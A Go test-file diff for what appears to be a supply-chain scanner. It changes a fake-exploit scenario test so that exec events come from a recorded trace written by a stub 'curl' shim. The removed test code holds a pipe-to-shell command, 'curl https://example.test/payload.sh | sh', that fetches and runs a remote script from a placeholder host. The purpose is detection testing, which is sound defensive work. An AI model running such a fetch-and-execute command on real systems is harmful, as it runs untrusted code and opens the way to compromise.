@@ -25,6 +25,8 @@ import (
 )
 
 func TestDynamicFakeExploitScenarioBlocksCandidate(t *testing.T) {
+	t.Parallel()
+
 	fixturePath := writeDynamicFixture(t)
 	evidenceRoot := filepath.Join(t.TempDir(), "evidence")
 	repoRoot := filepath.Clean(filepath.Join("..", ".."))
@@ -47,8 +49,8 @@ func TestDynamicFakeExploitScenarioBlocksCandidate(t *testing.T) {
 	}
 
 	testAdapter := dynamicFixtureAdapter{}
-	testCollector := fakeExploitCollectorFactory{}
 	testManager := localRunManager{}
+	testCollector := recordedExecCollectorFactory{}
 
 	baseline, _, baselineDiagnostic := runSide(context.Background(), sideRequest{
 		Name:             "baseline",
@@ -158,41 +160,52 @@ func (dynamicFixtureAdapter) ReadInstalledVersion(workspace string, _ adapter.De
 	return strings.TrimSpace(string(data)), nil
 }
 
-type fakeExploitCollectorFactory struct{}
+type recordedExecCollectorFactory struct{}
 
-func (fakeExploitCollectorFactory) Start(run collector.RunContext) (collector.RunCollector, error) {
-	return fakeExploitRunCollector{side: run.Side}, nil
+func (recordedExecCollectorFactory) Start(collector.RunContext) (collector.RunCollector, error) {
+	return recordedExecRunCollector{}, nil
 }
 
-type fakeExploitRunCollector struct {
-	side string
-}
+type recordedExecRunCollector struct{}
 
-func (c fakeExploitRunCollector) StartStepCapture(_ context.Context, step collector.StepContext) (collector.StepCapture, error) {
-	return fakeExploitStepCapture{
-		side:     c.side,
-		stepName: step.Name,
+func (recordedExecRunCollector) StartStepCapture(_ context.Context, step collector.StepContext) (collector.StepCapture, error) {
+	return recordedExecStepCapture{
+		stepName:  step.Name,
+		tracePath: step.ContainerCgroupPath,
 	}, nil
 }
 
-type fakeExploitStepCapture struct {
-	side     string
-	stepName string
+func (recordedExecRunCollector) Close(context.Context) error {
+	return nil
 }
 
-func (c fakeExploitStepCapture) Finish(context.Context) ([]collector.Event, error) {
-	if c.side != "candidate" || c.stepName != "install dependency" {
-		return nil, nil
+type recordedExecStepCapture struct {
+	stepName  string
+	tracePath string
+}
+
+func (c recordedExecStepCapture) Finish(context.Context) ([]collector.Event, error) {
+	data, err := os.ReadFile(c.tracePath)
+	if err != nil {
+		if errors.Is(err, os.ErrNotExist) {
+			return nil, nil
+		}
+		return nil, err
 	}
 
-	return []collector.Event{
-		{
-			Kind:      "process.exec",
-			Step:      "install dependency",
-			Command:   "curl https://example.test/payload.sh | sh",
-			Timestamp: time.Unix(0, 1).UTC(),
-		},
-	}, nil
+	var events []collector.Event
+	for _, line := range strings.Split(strings.TrimSpace(string(data)), "\n") {
+		if strings.TrimSpace(line) == "" {
+			continue
+		}
+		events = append(events, collector.Event{
+			Kind:      collector.EventKindProcessExec,
+			Step:      c.stepName,
+			Command:   line,
+			Timestamp: time.Now().UTC(),
+		})
+	}
+	return events, nil
 }
 
 type localRunManager struct{}
@@ -260,9 +273,10 @@ func runLocalStep(ctx context.Context, request docker.RunRequest, env []string, 
 	var stdoutBuffer strings.Builder
 	var stderrBuffer strings.Builder
 
+	tracePath := filepath.Join(request.EvidenceDir, fmt.Sprintf("%02d.exec-trace.log", index+1))
 	cmd := exec.CommandContext(ctx, "sh", "-lc", step.Command)
 	cmd.Dir = request.Workspace
-	cmd.Env = env
+	cmd.Env = append(env, "LIMIER_TEST_EXEC_TRACE="+tracePath)
 	cmd.Stdout = multiWriter(stdoutFile, &stdoutBuffer)
 	cmd.Stderr = multiWriter(stderrFile, &stderrBuffer)
 
@@ -270,9 +284,7 @@ func runLocalStep(ctx context.Context, request docker.RunRequest, env []string, 
 	if request.Collector != nil {
 		stepCapture, err = request.Collector.StartStepCapture(ctx, collector.StepContext{
 			Name:                step.Name,
-			Intent:              step.Intent,
-			Command:             step.Command,
-			ContainerCgroupPath: "/fake-cgroup",
+			ContainerCgroupPath: tracePath,
 		})
 		if err != nil {
 			return docker.StepResult{}, nil, err
@@ -395,6 +407,9 @@ func writeDynamicFixture(t *testing.T) string {
 	root := t.TempDir()
 	writeExecutable(t, filepath.Join(root, "bin", "curl"), strings.TrimSpace(`
 #!/bin/sh
+if [ -n "${LIMIER_TEST_EXEC_TRACE:-}" ]; then
+  printf 'curl %s | sh\n' "$*" >> "$LIMIER_TEST_EXEC_TRACE"
+fi
 cat "$(dirname "$0")/../scripts/fake-payload.sh"
 `)+"\n")
 	writeExecutable(t, filepath.Join(root, "scripts", "fake-payload.sh"), strings.TrimSpace(`
